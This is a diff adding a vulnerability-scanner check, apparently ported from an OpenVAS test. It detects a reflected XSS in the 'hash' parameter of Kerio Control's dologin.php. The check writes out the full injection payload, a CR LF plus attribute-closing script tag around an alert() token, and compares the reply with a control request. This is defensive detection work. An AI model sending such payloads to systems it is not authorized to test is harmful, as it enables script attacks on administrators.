@@ -1,0 +1,98 @@
+# Kerio Control < 9.1.3 — admin/internal/dologin.php "hash" parameter reflected XSS (no CVE)
+#
+# dologin.php of the Kerio Control web administration answers with a 302 whose body quotes the "hash" parameter in an
+# anchor ("... <a href=...>hash</a>") without encoding; a value starting with CR LF and closing the attribute injects
+# markup. The 302 carries no Location header, so a browser renders the body.
+#
+# Detection (QoD 75): GET /admin/internal/dologin.php?hash=%0D%0A%22%3E%3Cscript%3Ealert(/noctis-<token>/);%3C/script%3E%3C!--
+# must answer 302 without a Location header and hold  "><script>alert(/noctis-<token>/);</script><!--</a>  in its body
+# (decoded, so a page that merely echoes the raw query never matches). Control: the same request to a path that cannot
+# exist must not hold the markup. Read-only.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_kerio_control_9_1_3.nasl (GPL-2.0-only), which sends alert(/vt-xss-test/).
+# Improvement over the NVT: random token and a control request.
+uid: 4e5b8d75-3ee5-473f-9bd9-28baaa180ddb
+name: "Kerio Control dologin.php hash parameter XSS"
+description: |
+  Kerio Control before 9.1.3 prints the hash parameter of /admin/internal/dologin.php into the body of its 302 reply
+  without encoding, which allows cross-site scripting against administrators who follow a crafted link.
+
+  The test requests dologin.php with a hash value that closes the anchor and opens a script element around a random
+  token and reports the vulnerability when the 302 reply, which has no Location header, holds that markup decoded.
+  A second request to a path that does not exist must not hold it, so catch-all pages are not reported. Both
+  requests only read.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [kerio, kerio-control, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2016/gb_kerio_control_9_1_3.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "nc" + rand_hex(5);
+      #{ tok: t, tag: "\"><script>alert(/noctis-" + t + "/);</script><!--</a>" }
+    store_as: q
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, headers: {}, body: ""}
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/admin/internal/dologin.php?hash=%0D%0A%22%3E%3Cscript%3Ealert(/noctis-{{q.tok}}/);%3C/script%3E%3C!--"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: probe
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(probe.body) == "string" { probe.body } else { "" };
+      #{ hit: probe.status == 302 && type_of(probe.headers["location"]) != "string" && stridx(b, q.tag) >= 0 }
+    store_as: res
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/admin/internal/noctis-none/dologin.php?hash=%0D%0A%22%3E%3Cscript%3Ealert(/noctis-{{q.tok}}/);%3C/script%3E%3C!--"
+    condition: "res.hit"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let cb = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      if res.hit && ctl.status > 0 && stridx(cb, q.tag) < 0 { "KERIOXSS" } else { "none" }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v
+    pattern: "^KERIOXSS$"
+    on_match:
+      finding:
+        title: "Kerio Control dologin.php hash parameter XSS"
+        description: "dologin.php printed the hash value into the body of its redirect reply with the anchor closed and a script element opened, while the same request to a path that does not exist did not, so the value is inserted without encoding and an attacker can run script in an administrator's browser by luring them to a crafted link."
+        remediation: "Upgrade Kerio Control to 9.1.3 or later."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /admin/internal/dologin.php?hash= with CR LF, an attribute-closing quote and a script element returned a 302 without Location whose body held the markup; the same request to a path that does not exist did not"
